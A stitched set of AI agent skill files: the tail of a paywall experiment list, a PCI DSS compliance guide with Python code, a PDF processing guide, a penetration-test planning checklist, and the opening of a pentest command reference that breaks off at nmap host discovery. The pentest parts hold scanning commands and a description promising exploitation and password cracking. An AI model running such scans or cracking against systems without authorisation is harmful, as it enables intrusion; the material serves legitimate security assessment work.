+- Trial extension offer for engaged users
+- Second trial offer for expired/churned users
+
+**Trial Expiration**
+- Countdown timer visibility (always vs. near end)
+- Email reminders: frequency and timing
+- Grace period after expiration vs. immediate downgrade
+- "Last chance" offer with discount
+- Pause option vs. immediate cancellation
+
+**Upgrade Path**
+- One-click upgrade from paywall vs. separate checkout
+- Pre-filled payment info for returning users
+- Multiple payment methods offered
+- Quarterly plan option alongside monthly/annual
+- Team invite flow for solo-to-team conversion
+
+---
+
+### Personalization Experiments
+
+**Usage-Based**
+- Personalize paywall copy based on features used
+- Highlight most-used premium features
+- Show usage stats ("You've created 50 projects")
+- Recommend plan based on behavior patterns
+- Dynamic feature emphasis based on user segment
+
+**Segment-Specific**
+- Different paywall for power users vs. casual users
+- B2B vs. B2C messaging variations
+- Industry-specific value propositions
+- Role-based feature highlighting
+- Traffic source-based messaging
+
+---
+
+### Frequency & UX Experiments
+
+**Frequency Capping**
+- Test number of prompts per session
+- Cool-down period after dismiss (hours vs. days)
+- Escalating urgency over time vs. consistent messaging
+- Once per feature vs. consolidated prompts
+- Re-show rules after major engagement
+
+**Dismiss Behavior**
+- "Maybe later" vs. "No thanks" vs. "Remind me tomorrow"
+- Ask reason for declining
+- Offer alternative (lower tier, annual discount)
+- Exit survey on dismiss
+- Friendly vs. neutral decline copy
+
+---
+
+## Questions to Ask
+
+If you need more context:
+1. What's your current free → paid conversion rate?
+2. What triggers upgrade prompts today?
+3. What features are behind the paywall?
+4. What's your "aha moment" for users?
+5. What pricing model? (per seat, usage, flat)
+6. Mobile app, web app, or both?
+
+---
+
+## Related Skills
+
+- **page-cro**: For public pricing page optimization
+- **onboarding-cro**: For driving to aha moment before upgrade
+- **ab-test-setup**: For testing paywall variations
+- **analytics-tracking**: For measuring upgrade funnel
+
+
+
+# Skill: pci-compliance
+
+---
+name: pci-compliance
+description: Implement PCI DSS compliance requirements for secure handling of payment card data and payment systems. Use when securing payment processing, achieving PCI compliance, or implementing payment card security measures.
+---
+
+# PCI Compliance
+
+Master PCI DSS (Payment Card Industry Data Security Standard) compliance for secure payment processing and handling of cardholder data.
+
+## Do not use this skill when
+
+- The task is unrelated to pci compliance
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Use this skill when
+
+- Building payment processing systems
+- Handling credit card information
+- Implementing secure payment flows
+- Conducting PCI compliance audits
+- Reducing PCI compliance scope
+- Implementing tokenization and encryption
+- Preparing for PCI DSS assessments
+
+## PCI DSS Requirements (12 Core Requirements)
+
+### Build and Maintain Secure Network
+1. Install and maintain firewall configuration
+2. Don't use vendor-supplied defaults for passwords
+
+### Protect Cardholder Data
+3. Protect stored cardholder data
+4. Encrypt transmission of cardholder data across public networks
+
+### Maintain Vulnerability Management
+5. Protect systems against malware
+6. Develop and maintain secure systems and applications
+
+### Implement Strong Access Control
+7. Restrict access to cardholder data by business need-to-know
+8. Identify and authenticate access to system components
+9. Restrict physical access to cardholder data
+
+### Monitor and Test Networks
+10. Track and monitor all access to network resources and cardholder data
+11. Regularly test security systems and processes
+
+### Maintain Information Security Policy
+12. Maintain a policy that addresses information security
+
+## Compliance Levels
+
+**Level 1**: > 6 million transactions/year (annual ROC required)
+**Level 2**: 1-6 million transactions/year (annual SAQ)
+**Level 3**: 20,000-1 million e-commerce transactions/year
+**Level 4**: < 20,000 e-commerce or < 1 million total transactions
+
+## Data Minimization (Never Store)
+
+```python
+# NEVER STORE THESE
+PROHIBITED_DATA = {
+    'full_track_data': 'Magnetic stripe data',
+    'cvv': 'Card verification code/value',
+    'pin': 'PIN or PIN block'
+}
+
+# CAN STORE (if encrypted)
+ALLOWED_DATA = {
+    'pan': 'Primary Account Number (card number)',
+    'cardholder_name': 'Name on card',
+    'expiration_date': 'Card expiration',
+    'service_code': 'Service code'
+}
+
+class PaymentData:
+    """Safe payment data handling."""
+
+    def __init__(self):
+        self.prohibited_fields = ['cvv', 'cvv2', 'cvc', 'pin']
+
+    def sanitize_log(self, data):
+        """Remove sensitive data from logs."""
+        sanitized = data.copy()
+
+        # Mask PAN
+        if 'card_number' in sanitized:
+            card = sanitized['card_number']
+            sanitized['card_number'] = f"{card[:6]}{'*' * (len(card) - 10)}{card[-4:]}"
+
+        # Remove prohibited data
+        for field in self.prohibited_fields:
+            sanitized.pop(field, None)
+
+        return sanitized
+
+    def validate_no_prohibited_storage(self, data):
+        """Ensure no prohibited data is being stored."""
+        for field in self.prohibited_fields:
+            if field in data:
+                raise SecurityError(f"Attempting to store prohibited field: {field}")
+```
+
+## Tokenization
+
+### Using Payment Processor Tokens
+```python
+import stripe
+
+class TokenizedPayment:
+    """Handle payments using tokens (no card data on server)."""
+
+    @staticmethod
+    def create_payment_method_token(card_details):
+        """Create token from card details (client-side only)."""
+        # THIS SHOULD ONLY BE DONE CLIENT-SIDE WITH STRIPE.JS
+        # NEVER send card details to your server
+
+        """
+        // Frontend JavaScript
+        const stripe = Stripe('pk_...');
+
+        const {token, error} = await stripe.createToken({
+            card: {
+                number: '4242424242424242',
+                exp_month: 12,
+                exp_year: 2024,
+                cvc: '123'
+            }
+        });
+
+        // Send token.id to server (NOT card details)
+        """
+        pass
+
+    @staticmethod
+    def charge_with_token(token_id, amount):
+        """Charge using token (server-side)."""
+        # Your server only sees the token, never the card number
+        stripe.api_key = "sk_..."
+
+        charge = stripe.Charge.create(
+            amount=amount,
+            currency="usd",
+            source=token_id,  # Token instead of card details
+            description="Payment"
+        )
+
+        return charge
+
+    @staticmethod
+    def store_payment_method(customer_id, payment_method_token):
+        """Store payment method as token for future use."""
+        stripe.Customer.modify(
+            customer_id,
+            source=payment_method_token
+        )
+
+        # Store only customer_id and payment_method_id in your database
+        # NEVER store actual card details
+        return {
+            'customer_id': customer_id,
+            'has_payment_method': True
+            # DO NOT store: card number, CVV, etc.
+        }
+```
+
+### Custom Tokenization (Advanced)
+```python
+import secrets
+from cryptography.fernet import Fernet
+
+class TokenVault:
+    """Secure token vault for card data (if you must store it)."""
+
+    def __init__(self, encryption_key):
+        self.cipher = Fernet(encryption_key)
+        self.vault = {}  # In production: use encrypted database
+
+    def tokenize(self, card_data):
+        """Convert card data to token."""
+        # Generate secure random token
+        token = secrets.token_urlsafe(32)
+
+        # Encrypt card data
+        encrypted = self.cipher.encrypt(json.dumps(card_data).encode())
+
+        # Store token -> encrypted data mapping
+        self.vault[token] = encrypted
+
+        return token
+
+    def detokenize(self, token):
+        """Retrieve card data from token."""
+        encrypted = self.vault.get(token)
+        if not encrypted:
+            raise ValueError("Token not found")
+
+        # Decrypt
+        decrypted = self.cipher.decrypt(encrypted)
+        return json.loads(decrypted.decode())
+
+    def delete_token(self, token):
+        """Remove token from vault."""
+        self.vault.pop(token, None)
+```
+
+## Encryption
+
+### Data at Rest
+```python
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+import os
+
+class EncryptedStorage:
+    """Encrypt data at rest using AES-256-GCM."""
+
+    def __init__(self, encryption_key):
+        """Initialize with 256-bit key."""
+        self.key = encryption_key  # Must be 32 bytes
+
+    def encrypt(self, plaintext):
+        """Encrypt data."""
+        # Generate random nonce
+        nonce = os.urandom(12)
+
+        # Encrypt
+        aesgcm = AESGCM(self.key)
+        ciphertext = aesgcm.encrypt(nonce, plaintext.encode(), None)
+
+        # Return nonce + ciphertext
+        return nonce + ciphertext
+
+    def decrypt(self, encrypted_data):
+        """Decrypt data."""
+        # Extract nonce and ciphertext
+        nonce = encrypted_data[:12]
+        ciphertext = encrypted_data[12:]
+
+        # Decrypt
+        aesgcm = AESGCM(self.key)
+        plaintext = aesgcm.decrypt(nonce, ciphertext, None)
+
+        return plaintext.decode()
+
+# Usage
+storage = EncryptedStorage(os.urandom(32))
+encrypted_pan = storage.encrypt("4242424242424242")
+# Store encrypted_pan in database
+```
+
+### Data in Transit
+```python
+# Always use TLS 1.2 or higher
+# Flask/Django example
+app.config['SESSION_COOKIE_SECURE'] = True  # HTTPS only
+app.config['SESSION_COOKIE_HTTPONLY'] = True
+app.config['SESSION_COOKIE_SAMESITE'] = 'Strict'
+
+# Enforce HTTPS
+from flask_talisman import Talisman
+Talisman(app, force_https=True)
+```
+
+## Access Control
+
+```python
+from functools import wraps
+from flask import session
+
+def require_pci_access(f):
+    """Decorator to restrict access to cardholder data."""
+    @wraps(f)
+    def decorated_function(*args, **kwargs):
+        user = session.get('user')
+
+        # Check if user has PCI access role
+        if not user or 'pci_access' not in user.get('roles', []):
+            return {'error': 'Unauthorized access to cardholder data'}, 403
+
+        # Log access attempt
+        audit_log(
+            user=user['id'],
+            action='access_cardholder_data',
+            resource=f.__name__
+        )
+
+        return f(*args, **kwargs)
+
+    return decorated_function
+
+@app.route('/api/payment-methods')
+@require_pci_access
+def get_payment_methods():
+    """Retrieve payment methods (restricted access)."""
+    # Only accessible to users with pci_access role
+    pass
+```
+
+## Audit Logging
+
+```python
+import logging
+from datetime import datetime
+
+class PCIAuditLogger:
+    """PCI-compliant audit logging."""
+
+    def __init__(self):
+        self.logger = logging.getLogger('pci_audit')
+        # Configure to write to secure, append-only log
+
+    def log_access(self, user_id, resource, action, result):
+        """Log access to cardholder data."""
+        entry = {
+            'timestamp': datetime.utcnow().isoformat(),
+            'user_id': user_id,
+            'resource': resource,
+            'action': action,
+            'result': result,
+            'ip_address': request.remote_addr
+        }
+
+        self.logger.info(json.dumps(entry))
+
+    def log_authentication(self, user_id, success, method):
+        """Log authentication attempt."""
+        entry = {
+            'timestamp': datetime.utcnow().isoformat(),
+            'user_id': user_id,
+            'event': 'authentication',
+            'success': success,
+            'method': method,
+            'ip_address': request.remote_addr
+        }
+
+        self.logger.info(json.dumps(entry))
+
+# Usage
+audit = PCIAuditLogger()
+audit.log_access(user_id=123, resource='payment_methods', action='read', result='success')
+```
+
+## Security Best Practices
+
+### Input Validation
+```python
+import re
+
+def validate_card_number(card_number):
+    """Validate card number format (Luhn algorithm)."""
+    # Remove spaces and dashes
+    card_number = re.sub(r'[\s-]', '', card_number)
+
+    # Check if all digits
+    if not card_number.isdigit():
+        return False
+
+    # Luhn algorithm
+    def luhn_checksum(card_num):
+        def digits_of(n):
+            return [int(d) for d in str(n)]
+
+        digits = digits_of(card_num)
+        odd_digits = digits[-1::-2]
+        even_digits = digits[-2::-2]
+        checksum = sum(odd_digits)
+        for d in even_digits:
+            checksum += sum(digits_of(d * 2))
+        return checksum % 10
+
+    return luhn_checksum(card_number) == 0
+
+def sanitize_input(user_input):
+    """Sanitize user input to prevent injection."""
+    # Remove special characters
+    # Validate against expected format
+    # Escape for database queries
+    pass
+```
+
+## PCI DSS SAQ (Self-Assessment Questionnaire)
+
+### SAQ A (Least Requirements)
+- E-commerce using hosted payment page
+- No card data on your systems
+- ~20 questions
+
+### SAQ A-EP
+- E-commerce with embedded payment form
+- Uses JavaScript to handle card data
+- ~180 questions
+
+### SAQ D (Most Requirements)
+- Store, process, or transmit card data
+- Full PCI DSS requirements
+- ~300 questions
+
+## Compliance Checklist
+
+```python
+PCI_COMPLIANCE_CHECKLIST = {
+    'network_security': [
+        'Firewall configured and maintained',
+        'No vendor default passwords',
+        'Network segmentation implemented'
+    ],
+    'data_protection': [
+        'No storage of CVV, track data, or PIN',
+        'PAN encrypted when stored',
+        'PAN masked when displayed',
+        'Encryption keys properly managed'
+    ],
+    'vulnerability_management': [
+        'Anti-virus installed and updated',
+        'Secure development practices',
+        'Regular security patches',
+        'Vulnerability scanning performed'
+    ],
+    'access_control': [
+        'Access restricted by role',
+        'Unique IDs for all users',
+        'Multi-factor authentication',
+        'Physical security measures'
+    ],
+    'monitoring': [
+        'Audit logs enabled',
+        'Log review process',
+        'File integrity monitoring',
+        'Regular security testing'
+    ],
+    'policy': [
+        'Security policy documented',
+        'Risk assessment performed',
+        'Security awareness training',
+        'Incident response plan'
+    ]
+}
+```
+
+## Resources
+
+- **references/data-minimization.md**: Never store prohibited data
+- **references/tokenization.md**: Tokenization strategies
+- **references/encryption.md**: Encryption requirements
+- **references/access-control.md**: Role-based access
+- **references/audit-logging.md**: Comprehensive logging
+- **assets/pci-compliance-checklist.md**: Complete checklist
+- **assets/encrypted-storage.py**: Encryption utilities
+- **scripts/audit-payment-system.sh**: Compliance audit script
+
+## Common Violations
+
+1. **Storing CVV**: Never store card verification codes
+2. **Unencrypted PAN**: Card numbers must be encrypted at rest
+3. **Weak Encryption**: Use AES-256 or equivalent
+4. **No Access Controls**: Restrict who can access cardholder data
+5. **Missing Audit Logs**: Must log all access to payment data
+6. **Insecure Transmission**: Always use TLS 1.2+
+7. **Default Passwords**: Change all default credentials
+8. **No Security Testing**: Regular penetration testing required
+
+## Reducing PCI Scope
+
+1. **Use Hosted Payments**: Stripe Checkout, PayPal, etc.
+2. **Tokenization**: Replace card data with tokens
+3. **Network Segmentation**: Isolate cardholder data environment
+4. **Outsource**: Use PCI-compliant payment processors
+5. **No Storage**: Never store full card details
+
+By minimizing systems that touch card data, you reduce compliance burden significantly.
+
+
+
+# Skill: pdf-official
+
+---
+name: pdf
+description: Comprehensive PDF manipulation toolkit for extracting text and tables, creating new PDFs, merging/splitting documents, and handling forms. When Claude needs to fill in a PDF form or programmatically process, generate, or analyze PDF documents at scale.
+license: Proprietary. LICENSE.txt has complete terms
+---
+
+# PDF Processing Guide
+
+## Overview
+
+This guide covers essential PDF processing operations using Python libraries and command-line tools. For advanced features, JavaScript libraries, and detailed examples, see reference.md. If you need to fill out a PDF form, read forms.md and follow its instructions.
+
+## Quick Start
+
+```python
+from pypdf import PdfReader, PdfWriter
+
+# Read a PDF
+reader = PdfReader("document.pdf")
+print(f"Pages: {len(reader.pages)}")
+
+# Extract text
+text = ""
+for page in reader.pages:
+    text += page.extract_text()
+```
+
+## Python Libraries
+
+### pypdf - Basic Operations
+
+#### Merge PDFs
+```python
+from pypdf import PdfWriter, PdfReader
+
+writer = PdfWriter()
+for pdf_file in ["doc1.pdf", "doc2.pdf", "doc3.pdf"]:
+    reader = PdfReader(pdf_file)
+    for page in reader.pages:
+        writer.add_page(page)
+
+with open("merged.pdf", "wb") as output:
+    writer.write(output)
+```
+
+#### Split PDF
+```python
+reader = PdfReader("input.pdf")
+for i, page in enumerate(reader.pages):
+    writer = PdfWriter()
+    writer.add_page(page)
+    with open(f"page_{i+1}.pdf", "wb") as output:
+        writer.write(output)
+```
+
+#### Extract Metadata
+```python
+reader = PdfReader("document.pdf")
+meta = reader.metadata
+print(f"Title: {meta.title}")
+print(f"Author: {meta.author}")
+print(f"Subject: {meta.subject}")
+print(f"Creator: {meta.creator}")
+```
+
+#### Rotate Pages
+```python
+reader = PdfReader("input.pdf")
+writer = PdfWriter()
+
+page = reader.pages[0]
+page.rotate(90)  # Rotate 90 degrees clockwise
+writer.add_page(page)
+
+with open("rotated.pdf", "wb") as output:
+    writer.write(output)
+```
+
+### pdfplumber - Text and Table Extraction
+
+#### Extract Text with Layout
+```python
+import pdfplumber
+
+with pdfplumber.open("document.pdf") as pdf:
+    for page in pdf.pages:
+        text = page.extract_text()
+        print(text)
+```
+
+#### Extract Tables
+```python
+with pdfplumber.open("document.pdf") as pdf:
+    for i, page in enumerate(pdf.pages):
+        tables = page.extract_tables()
+        for j, table in enumerate(tables):
+            print(f"Table {j+1} on page {i+1}:")
+            for row in table:
+                print(row)
+```
+
+#### Advanced Table Extraction
+```python
+import pandas as pd
+
+with pdfplumber.open("document.pdf") as pdf:
+    all_tables = []
+    for page in pdf.pages:
+        tables = page.extract_tables()
+        for table in tables:
+            if table:  # Check if table is not empty
+                df = pd.DataFrame(table[1:], columns=table[0])
+                all_tables.append(df)
+
+# Combine all tables
+if all_tables:
+    combined_df = pd.concat(all_tables, ignore_index=True)
+    combined_df.to_excel("extracted_tables.xlsx", index=False)
+```
+
+### reportlab - Create PDFs
+
+#### Basic PDF Creation
+```python
+from reportlab.lib.pagesizes import letter
+from reportlab.pdfgen import canvas
+
+c = canvas.Canvas("hello.pdf", pagesize=letter)
+width, height = letter
+
+# Add text
+c.drawString(100, height - 100, "Hello World!")
+c.drawString(100, height - 120, "This is a PDF created with reportlab")
+
+# Add a line
+c.line(100, height - 140, 400, height - 140)
+
+# Save
+c.save()
+```
+
+#### Create PDF with Multiple Pages
+```python
+from reportlab.lib.pagesizes import letter
+from reportlab.platypus import SimpleDocTemplate, Paragraph, Spacer, PageBreak
+from reportlab.lib.styles import getSampleStyleSheet
+
+doc = SimpleDocTemplate("report.pdf", pagesize=letter)
+styles = getSampleStyleSheet()
+story = []
+
+# Add content
+title = Paragraph("Report Title", styles['Title'])
+story.append(title)
+story.append(Spacer(1, 12))
+
+body = Paragraph("This is the body of the report. " * 20, styles['Normal'])
+story.append(body)
+story.append(PageBreak())
+
+# Page 2
+story.append(Paragraph("Page 2", styles['Heading1']))
+story.append(Paragraph("Content for page 2", styles['Normal']))
+
+# Build PDF
+doc.build(story)
+```
+
+## Command-Line Tools
+
+### pdftotext (poppler-utils)
+```bash
+# Extract text
+pdftotext input.pdf output.txt
+
+# Extract text preserving layout
+pdftotext -layout input.pdf output.txt
+
+# Extract specific pages
+pdftotext -f 1 -l 5 input.pdf output.txt  # Pages 1-5
+```
+
+### qpdf
+```bash
+# Merge PDFs
+qpdf --empty --pages file1.pdf file2.pdf -- merged.pdf
+
+# Split pages
+qpdf input.pdf --pages . 1-5 -- pages1-5.pdf
+qpdf input.pdf --pages . 6-10 -- pages6-10.pdf
+
+# Rotate pages
+qpdf input.pdf output.pdf --rotate=+90:1  # Rotate page 1 by 90 degrees
+
+# Remove password
+qpdf --password=mypassword --decrypt encrypted.pdf decrypted.pdf
+```
+
+### pdftk (if available)
+```bash
+# Merge
+pdftk file1.pdf file2.pdf cat output merged.pdf
+
+# Split
+pdftk input.pdf burst
+
+# Rotate
+pdftk input.pdf rotate 1east output rotated.pdf
+```
+
+## Common Tasks
+
+### Extract Text from Scanned PDFs
+```python
+# Requires: pip install pytesseract pdf2image
+import pytesseract
+from pdf2image import convert_from_path
+
+# Convert PDF to images
+images = convert_from_path('scanned.pdf')
+
+# OCR each page
+text = ""
+for i, image in enumerate(images):
+    text += f"Page {i+1}:\n"
+    text += pytesseract.image_to_string(image)
+    text += "\n\n"
+
+print(text)
+```
+
+### Add Watermark
+```python
+from pypdf import PdfReader, PdfWriter
+
+# Create watermark (or load existing)
+watermark = PdfReader("watermark.pdf").pages[0]
+
+# Apply to all pages
+reader = PdfReader("document.pdf")
+writer = PdfWriter()
+
+for page in reader.pages:
+    page.merge_page(watermark)
+    writer.add_page(page)
+
+with open("watermarked.pdf", "wb") as output:
+    writer.write(output)
+```
+
+### Extract Images
+```bash
+# Using pdfimages (poppler-utils)
+pdfimages -j input.pdf output_prefix
+
+# This extracts all images as output_prefix-000.jpg, output_prefix-001.jpg, etc.
+```
+
+### Password Protection
+```python
+from pypdf import PdfReader, PdfWriter
+
+reader = PdfReader("input.pdf")
+writer = PdfWriter()
+
+for page in reader.pages:
+    writer.add_page(page)
+
+# Add password
+writer.encrypt("userpassword", "ownerpassword")
+
+with open("encrypted.pdf", "wb") as output:
+    writer.write(output)
+```
+
+## Quick Reference
+
+| Task | Best Tool | Command/Code |
+|------|-----------|--------------|
+| Merge PDFs | pypdf | `writer.add_page(page)` |
+| Split PDFs | pypdf | One page per file |
+| Extract text | pdfplumber | `page.extract_text()` |
+| Extract tables | pdfplumber | `page.extract_tables()` |
+| Create PDFs | reportlab | Canvas or Platypus |
+| Command line merge | qpdf | `qpdf --empty --pages ...` |
+| OCR scanned PDFs | pytesseract | Convert to image first |
+| Fill PDF forms | pdf-lib or pypdf (see forms.md) | See forms.md |
+
+## Next Steps
+
+- For advanced pypdfium2 usage, see reference.md
+- For JavaScript libraries (pdf-lib), see reference.md
+- If you need to fill out a PDF form, follow the instructions in forms.md
+- For troubleshooting guides, see reference.md
+
+
+
+# Skill: pentest-checklist
+
+---
+name: Pentest Checklist
+description: This skill should be used when the user asks to "plan a penetration test", "create a security assessment checklist", "prepare for penetration testing", "define pentest scope", "follow security testing best practices", or needs a structured methodology for penetration testing engagements.
+metadata:
+  author: zebbern
+  version: "1.1"
+---
+
+# Pentest Checklist
+
+## Purpose
+
+Provide a comprehensive checklist for planning, executing, and following up on penetration tests. Ensure thorough preparation, proper scoping, and effective remediation of discovered vulnerabilities.
+
+## Inputs/Prerequisites
+
+- Clear business objectives for testing
+- Target environment information
+- Budget and timeline constraints
+- Stakeholder contacts and authorization
+- Legal agreements and scope documents
+
+## Outputs/Deliverables
+
+- Defined pentest scope and objectives
+- Prepared testing environment
+- Security monitoring data
+- Vulnerability findings report
+- Remediation plan and verification
+
+## Core Workflow
+
+### Phase 1: Scope Definition
+
+#### Define Objectives
+
+- [ ] **Clarify testing purpose** - Determine goals (find vulnerabilities, compliance, customer assurance)
+- [ ] **Validate pentest necessity** - Ensure penetration test is the right solution
+- [ ] **Align outcomes with objectives** - Define success criteria
+
+**Reference Questions:**
+- Why are you doing this pentest?
+- What specific outcomes do you expect?
+- What will you do with the findings?
+
+#### Know Your Test Types
+
+| Type | Purpose | Scope |
+|------|---------|-------|
+| External Pentest | Assess external attack surface | Public-facing systems |
+| Internal Pentest | Assess insider threat risk | Internal network |
+| Web Application | Find application vulnerabilities | Specific applications |
+| Social Engineering | Test human security | Employees, processes |
+| Red Team | Full adversary simulation | Entire organization |
+
+#### Enumerate Likely Threats
+
+- [ ] **Identify high-risk areas** - Where could damage occur?
+- [ ] **Assess data sensitivity** - What data could be compromised?
+- [ ] **Review legacy systems** - Old systems often have vulnerabilities
+- [ ] **Map critical assets** - Prioritize testing targets
+
+#### Define Scope
+
+- [ ] **List in-scope systems** - IPs, domains, applications
+- [ ] **Define out-of-scope items** - Systems to avoid
+- [ ] **Set testing boundaries** - What techniques are allowed?
+- [ ] **Document exclusions** - Third-party systems, production data
+
+#### Budget Planning
+
+| Factor | Consideration |
+|--------|---------------|
+| Asset Value | Higher value = higher investment |
+| Complexity | More systems = more time |
+| Depth Required | Thorough testing costs more |
+| Reputation Value | Brand-name firms cost more |
+
+**Budget Reality Check:**
+- Cheap pentests often produce poor results
+- Align budget with asset criticality
+- Consider ongoing vs. one-time testing
+
+### Phase 2: Environment Preparation
+
+#### Prepare Test Environment
+
+- [ ] **Production vs. staging decision** - Determine where to test
+- [ ] **Set testing limits** - No DoS on production
+- [ ] **Schedule testing window** - Minimize business impact
+- [ ] **Create test accounts** - Provide appropriate access levels
+
+**Environment Options:**
+```
+Production  - Realistic but risky
+Staging     - Safer but may differ from production
+Clone       - Ideal but resource-intensive
+```
+
+#### Run Preliminary Scans
+
+- [ ] **Execute vulnerability scanners** - Find known issues first
+- [ ] **Fix obvious vulnerabilities** - Don't waste pentest time
+- [ ] **Document existing issues** - Share with testers
+
+**Common Pre-Scan Tools:**
+```bash
+# Network vulnerability scan
+nmap -sV --script vuln TARGET
+
+# Web vulnerability scan
+nikto -h http://TARGET
+```
+
+#### Review Security Policy
+
+- [ ] **Verify compliance requirements** - GDPR, PCI-DSS, HIPAA
+- [ ] **Document data handling rules** - Sensitive data procedures
+- [ ] **Confirm legal authorization** - Get written permission
+
+#### Notify Hosting Provider
+
+- [ ] **Check provider policies** - What testing is allowed?
+- [ ] **Submit authorization requests** - AWS, Azure, GCP requirements
+- [ ] **Document approvals** - Keep records
+
+**Cloud Provider Policies:**
+- AWS: https://aws.amazon.com/security/penetration-testing/
+- Azure: https://docs.microsoft.com/security/pentest
+- GCP: https://cloud.google.com/security/overview
+
+#### Freeze Developments
+
+- [ ] **Stop deployments during testing** - Maintain consistent environment
+- [ ] **Document current versions** - Record system states
+- [ ] **Avoid critical patches** - Unless security emergency
+
+### Phase 3: Expertise Selection
+
+#### Find Qualified Pentesters
+
+- [ ] **Seek recommendations** - Ask trusted sources
+- [ ] **Verify credentials** - OSCP, GPEN, CEH, CREST
+- [ ] **Check references** - Talk to previous clients
+- [ ] **Match expertise to scope** - Web, network, mobile specialists
+
+**Evaluation Criteria:**
+
+| Factor | Questions to Ask |
+|--------|------------------|
+| Experience | Years in field, similar projects |
+| Methodology | OWASP, PTES, custom approach |
+| Reporting | Sample reports, detail level |
+| Communication | Availability, update frequency |
+
+#### Define Methodology
+
+- [ ] **Select testing standard** - PTES, OWASP, NIST
+- [ ] **Determine access level** - Black box, gray box, white box
+- [ ] **Agree on techniques** - Manual vs. automated testing
+- [ ] **Set communication schedule** - Updates and escalation
+
+**Testing Approaches:**
+
+| Type | Access Level | Simulates |
+|------|-------------|-----------|
+| Black Box | No information | External attacker |
+| Gray Box | Partial access | Insider with limited access |
+| White Box | Full access | Insider/detailed audit |
+
+#### Define Report Format
+
+- [ ] **Review sample reports** - Ensure quality meets needs
+- [ ] **Specify required sections** - Executive summary, technical details
+- [ ] **Request machine-readable output** - CSV, XML for tracking
+- [ ] **Agree on risk ratings** - CVSS, custom scale
+
+**Report Should Include:**
+- Executive summary for management
+- Technical findings with evidence
+- Risk ratings and prioritization
+- Remediation recommendations
+- Retesting guidance
+
+### Phase 4: Monitoring
+
+#### Implement Security Monitoring
+
+- [ ] **Deploy IDS/IPS** - Intrusion detection systems
+- [ ] **Enable logging** - Comprehensive audit trails
+- [ ] **Configure SIEM** - Centralized log analysis
+- [ ] **Set up alerting** - Real-time notifications
+
+**Monitoring Tools:**
+```bash
+# Check security logs
+tail -f /var/log/auth.log
+tail -f /var/log/apache2/access.log
+
+# Monitor network
+tcpdump -i eth0 -w capture.pcap
+```
+
+#### Configure Logging
+
+- [ ] **Centralize logs** - Aggregate from all systems
+- [ ] **Set retention periods** - Keep logs for analysis
+- [ ] **Enable detailed logging** - Application and system level
+- [ ] **Test log collection** - Verify all sources working
+
+**Key Logs to Monitor:**
+- Authentication events
+- Application errors
+- Network connections
+- File access
+- System changes
+
+#### Monitor Exception Tools
+
+- [ ] **Track error rates** - Unusual spikes indicate testing
+- [ ] **Brief operations team** - Distinguish testing from attacks
+- [ ] **Document baseline** - Normal vs. pentest activity
+
+#### Watch Security Tools
+
+- [ ] **Review IDS alerts** - Separate pentest from real attacks
+- [ ] **Monitor WAF logs** - Track blocked attempts
+- [ ] **Check endpoint protection** - Antivirus detections
+
+### Phase 5: Remediation
+
+#### Ensure Backups
+
+- [ ] **Verify backup integrity** - Test restoration
+- [ ] **Document recovery procedures** - Know how to restore
+- [ ] **Separate backup access** - Protect from testing
+
+#### Reserve Remediation Time
+
+- [ ] **Allocate team availability** - Post-pentest analysis
+- [ ] **Schedule fix implementation** - Address findings
+- [ ] **Plan verification testing** - Confirm fixes work
+
+#### Patch During Testing Policy
+
+- [ ] **Generally avoid patching** - Maintain consistent environment
+- [ ] **Exception for critical issues** - Security emergencies only
+- [ ] **Communicate changes** - Inform pentesters of any changes
+
+#### Cleanup Procedure
+
+- [ ] **Remove test artifacts** - Backdoors, scripts, files
+- [ ] **Delete test accounts** - Remove pentester access
+- [ ] **Restore configurations** - Return to original state
+- [ ] **Verify cleanup complete** - Audit all changes
+
+#### Schedule Next Pentest
+
+- [ ] **Determine frequency** - Annual, quarterly, after changes
+- [ ] **Consider continuous testing** - Bug bounty, ongoing assessments
+- [ ] **Budget for future tests** - Plan ahead
+
+**Testing Frequency Factors:**
+- Release frequency
+- Regulatory requirements
+- Risk tolerance
+- Past findings severity
+
+## Quick Reference
+
+### Pre-Pentest Checklist
+
+```
+□ Scope defined and documented
+□ Authorization obtained
+□ Environment prepared
+□ Hosting provider notified
+□ Team briefed
+□ Monitoring enabled
+□ Backups verified
+```
+
+### Post-Pentest Checklist
+
+```
+□ Report received and reviewed
+□ Findings prioritized
+□ Remediation assigned
+□ Fixes implemented
+□ Verification testing scheduled
+□ Environment cleaned up
+□ Next test scheduled
+```
+
+## Constraints
+
+- Production testing carries inherent risks
+- Budget limitations affect thoroughness
+- Time constraints may limit coverage
+- Tester expertise varies significantly
+- Findings become stale quickly
+
+## Examples
+
+### Example 1: Quick Scope Definition
+
+```markdown
+**Target:** Corporate web application (app.company.com)
+**Type:** Gray box web application pentest
+**Duration:** 5 business days
+**Excluded:** DoS testing, production database access
+**Access:** Standard user account provided
+```
+
+### Example 2: Monitoring Setup
+
+```bash
+# Enable comprehensive logging
+sudo systemctl restart rsyslog
+sudo systemctl restart auditd
+
+# Start packet capture
+tcpdump -i eth0 -w /tmp/pentest_capture.pcap &
+```
+
+## Troubleshooting
+
+| Issue | Solution |
+|-------|----------|
+| Scope creep | Document and require change approval |
+| Testing impacts production | Schedule off-hours, use staging |
+| Findings disputed | Provide detailed evidence, retest |
+| Remediation delayed | Prioritize by risk, set deadlines |
+| Budget exceeded | Define clear scope, fixed-price contracts |
+
+
+
+# Skill: pentest-commands
+
+---
+name: Pentest Commands
+description: This skill should be used when the user asks to "run pentest commands", "scan with nmap", "use metasploit exploits", "crack passwords with hydra or john", "scan web vulnerabilities with nikto", "enumerate networks", or needs essential penetration testing command references.
+metadata:
+  author: zebbern
+  version: "1.1"
+---
+
+# Pentest Commands
+
+## Purpose
+
+Provide a comprehensive command reference for penetration testing tools including network scanning, exploitation, password cracking, and web application testing. Enable quick command lookup during security assessments.
+
+## Inputs/Prerequisites
+
+- Kali Linux or penetration testing distribution
+- Target IP addresses with authorization
+- Wordlists for brute forcing
+- Network access to target systems
+- Basic understanding of tool syntax
+
+## Outputs/Deliverables
+
+- Network enumeration results
+- Identified vulnerabilities
+- Exploitation payloads
+- Cracked credentials
+- Web vulnerability findings
+
+## Core Workflow
+
+### 1. Nmap Commands
+
+**Host Discovery:**
+
+```bash
+# Ping sweep
+nmap -sP 192.168.1.0/24
+
+# List IPs without scanning
+nmap -sL 192.168.1.0/24
+
+# Ping scan (host discovery)
